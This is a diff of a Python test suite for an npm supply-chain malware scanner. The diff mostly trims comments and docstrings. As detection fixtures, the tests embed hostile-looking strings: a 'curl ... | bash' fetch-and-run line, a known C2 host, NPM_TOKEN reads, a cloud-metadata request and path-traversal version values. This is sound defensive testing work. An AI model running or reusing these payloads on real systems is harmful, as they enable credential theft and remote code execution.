@@ -1,4 +1,4 @@
-"""Regression tests for scripts/scan_npm_packages.py. Run fully offline (network_blocker fixture)."""
+# SPDX-License-Identifier: AGPL-3.0-only
 
 from __future__ import annotations
 
@@ -29,7 +29,6 @@ def _run_scanner(lockfile: Path, *, timeout: int = 30) -> subprocess.CompletedPr
 
 
 def test_malicious_lockfile_exits_1():
-    """Structural IOCs alone (non-registry resolved URL + missing integrity) fail the scanner offline."""
     fixture = FIXTURES / "structural_only_lockfile.json"
     assert fixture.is_file(), fixture
     proc = _run_scanner(fixture)
@@ -78,7 +77,7 @@ def test_blocked_npm_versions_complete():
         f"expected at least 22 @squawk/* entries (full safedep.io enumeration), "
         f"got {len(squawk)}: {sorted(squawk)}"
     )
-    # @squawk/mcp must cover the full malicious range 0.9.1..0.9.5 (safedep.io enumeration).
+    # safedep.io enumerates the malicious @squawk/mcp range as 0.9.1..0.9.5.
     assert {"0.9.1", "0.9.2", "0.9.3", "0.9.4", "0.9.5"} <= table["@squawk/mcp"]
 
     uipath = [k for k in table if k.startswith("@uipath/")]
@@ -123,7 +122,6 @@ def test_blocked_npm_versions_complete():
     reason = "Fork 1 (BLOCKED_NPM_VERSIONS pre-fetch hook) not merged yet",
 )
 def test_blocked_npm_versions_short_circuits_download():
-    """Pre-fetch hook flags the malicious tanstack entry (exit 1) without hitting the npm registry."""
     fixture = FIXTURES / "malicious_lockfile.json"
     proc = _run_scanner(fixture, timeout = 10)
     assert proc.returncode == 1
@@ -132,7 +130,6 @@ def test_blocked_npm_versions_short_circuits_download():
 
 
 def _extract_pkg_with_ioc(ioc: str, tmp_path: Path) -> Path:
-    """Build a one-file npm package extract tree embedding `ioc` in package.json; return its root."""
     pkg_json = {
         "name": "ioc-fixture",
         "version": "0.0.1",
@@ -148,7 +145,6 @@ def _extract_pkg_with_ioc(ioc: str, tmp_path: Path) -> Path:
 
 
 def test_every_known_ioc_string_caught(tmp_path):
-    """Each KNOWN_IOC_STRINGS entry must be surfaced by scan_extracted_tree(); guards table drift."""
     iocs = snp.KNOWN_IOC_STRINGS
     assert iocs, "KNOWN_IOC_STRINGS unexpectedly empty"
 
@@ -171,7 +167,6 @@ def test_every_known_ioc_string_caught(tmp_path):
 
 
 def test_parse_lockfile_structural_findings():
-    """Structural-only fixture yields 2 structural findings and 0 entries."""
     entries, struct = snp.parse_lockfile(FIXTURES / "structural_only_lockfile.json")
     assert entries == []
     patterns = {f.pattern for f in struct}
@@ -201,7 +196,6 @@ def test_strip_keeps_url_in_string_and_template():
 
 
 def test_strip_regex_with_escaped_slashes_keeps_trailing_code():
-    # A naive "// = comment" stripper would eat `evil()`; the lexer must not.
     src = r"const re = /https?:\/\//g; evil();"
     out = _strip(src)
     assert out == src
@@ -229,7 +223,6 @@ def test_strip_only_applies_to_js_family():
         integrity = "sha512-z",
         lockfile_key = "node_modules/x",
     )
-    # scan_text_blob strips for .js but not for .json.
     yaml_like = 'url: "http://h"  # a yaml comment, not JS\n'
     assert "".endswith(snp._JS_FAMILY_SUFFIXES) is False
     assert ".js" in snp._JS_FAMILY_SUFFIXES and ".json" not in snp._JS_FAMILY_SUFFIXES
@@ -242,7 +235,7 @@ _PKG = snp.PackageEntry(
     integrity = "sha512-z",
     lockfile_key = "node_modules/x",
 )
-_BLOB = "QWxhZGRpbg" * 240  # ~2.4 KiB base64-ish
+_BLOB = "QWxhZGRpbg" * 240
 
 
 def test_real_payload_still_flags_after_stripping():
@@ -263,7 +256,6 @@ def test_payload_entirely_in_comment_is_suppressed():
 
 
 def test_ioc_in_assigned_string_survives_stripping():
-    # A real C2 host lives in a string literal, not a comment -> still caught.
     src = 'var c = "filev2.getsession.org"; // doc note\n'
     pats = {f.pattern for f in snp.scan_text_blob(_PKG, "m.js", src)}
     assert "known-ioc-string" in pats
@@ -293,8 +285,6 @@ def test_baseline_key_is_version_stable():
 
 
 def test_baseline_key_distinguishes_same_basename_diff_dir():
-    # Package-relative keying: the same basename in a different directory is a DIFFERENT key, so a new dist/ vs src/
-    # file is not silently suppressed.
     a = _finding("pkg@1.0.0", "package/dist/index.js", "obfuscated-blob")
     b = _finding("pkg@1.0.0", "package/src/index.js", "obfuscated-blob")
     assert snp._finding_key(a) != snp._finding_key(b)
@@ -342,8 +332,7 @@ def test_write_then_load_baseline_roundtrip(tmp_path):
 
 
 def test_baseline_reopens_on_changed_evidence(tmp_path):
-    # Same package/file/pattern but changed flagged code must reopen: the key now includes an
-    # evidence hash, so a new payload cannot ride a reviewed entry.
+    # The key includes an evidence hash, so a new payload cannot ride a reviewed entry.
     bl = tmp_path / "bl.json"
     listed = _finding(
         "left-pad@1.0.0", "package/dist/index.js", "obfuscated-blob", evidence = "fetch('http://ok')"
@@ -581,7 +570,6 @@ def _lifecycle_finding(body, frag):
 
 
 def test_lifecycle_fetch_exec_bounds_body_but_reopens():
-    # Evidence is a bounded snippet plus a whole-body digest, so the baseline stays small.
     pad = "# pad\n" * 5000
     old = "curl https://x.sh | bash\n" + pad + "echo done_old"
     new = "curl https://x.sh | bash\n" + pad + "echo done_evil"
@@ -610,7 +598,7 @@ def test_outbound_host_regex_literal_does_not_close_group_early():
 
 
 def test_evidence_overflow_binds_context_and_counts_all_matches():
-    # Every match past the display cap is still counted in the overflow digest AND bound by its logical-line context
+    # Matches past the display cap must still be counted and bound by their logical-line context.
     n = snp._MAX_EVIDENCE_MATCHES
     mk = lambda which: "".join(
         f"a{i} = process.env.NPM_TOKEN; tag{i} = {'evil' if i == n + 2 and which else 'safe'}\n"
@@ -623,7 +611,6 @@ def test_evidence_overflow_binds_context_and_counts_all_matches():
 
 
 def test_evidence_caps_match_count_with_digest_remainder():
-    # Past _MAX_EVIDENCE_MATCHES remaining matches fold into one digest to bound evidence size.
     over = snp._MAX_EVIDENCE_MATCHES + 20
     base = "".join(f"x{i} = process.env.NPM_TOKEN\n" for i in range(over))
     ev = snp._evidence(base, snp._JS_ENV_TOKEN)
@@ -641,7 +628,7 @@ def test_evidence_streams_overflow_count_is_exact():
     import re as _re
 
     m = _re.search(r"\(\+(\d+) more\)", ev)
-    assert m and int(m.group(1)) == extra  # every over-cap match counted
+    assert m and int(m.group(1)) == extra
     assert ev.count(" | ") <= snp._MAX_EVIDENCE_MATCHES
 
 
@@ -694,7 +681,7 @@ def test_outbound_host_config_reindent_is_stable():
 
 
 def test_evidence_preserves_intra_string_whitespace():
-    # Whitespace OUTSIDE string literals is normalized (reindent-stable), but whitespace INSIDE a literal is preserved
+    # Whitespace is normalized outside string literals but preserved inside them.
     a = "request('http://169.254.169.254/x', {\n  body: 'a b',\n});\n"
     b = "request('http://169.254.169.254/x', {\n  body: 'a    b',\n});\n"
     assert snp._finding_key(_host_finding(a)) != snp._finding_key(_host_finding(b))
@@ -745,8 +732,7 @@ def test_load_baseline_skips_non_dict_entries(tmp_path):
 
 
 def test_legacy_schema_baseline_is_ignored(tmp_path):
-    # A pre-v2 baseline stored basenames, whose keys are ambiguous under package-relative matching, so a populated
-    # legacy file is ignored (fail closed) rather than silently suppressing a different same-named file.
+    # Pre-v2 baselines store ambiguous basenames, so a populated one is ignored (fail closed).
     bl = tmp_path / "legacy.json"
     bl.write_text(
         json.dumps(
@@ -819,7 +805,7 @@ def test_outbound_cred_surface_host_config_binds_full_context():
 
 
 def test_committed_baseline_is_empty_and_valid():
-    # Shipped baseline must parse and (by design) suppress nothing: the live corpus is clean.
+    # The shipped baseline suppresses nothing by design: the live corpus is clean.
     path = REPO_ROOT / "scripts" / "scan_npm_packages_baseline.json"
     assert path.is_file()
     doc = json.loads(path.read_text(encoding = "utf-8"))
@@ -829,7 +815,7 @@ def test_committed_baseline_is_empty_and_valid():
 
 @pytest.mark.parametrize("version", ["../../victim", "1.0.0/../../../victim"])
 def test_scan_one_keeps_its_cleanup_inside_the_workspace(tmp_path, monkeypatch, version):
-    """Lockfile names and versions are untrusted: scan_one's rmtree must not leave the workspace."""
+    """Lockfile names and versions are untrusted."""
     workspace = tmp_path / "ws" / "inner"
     workspace.mkdir(parents = True)
     victim = tmp_path / "victim"
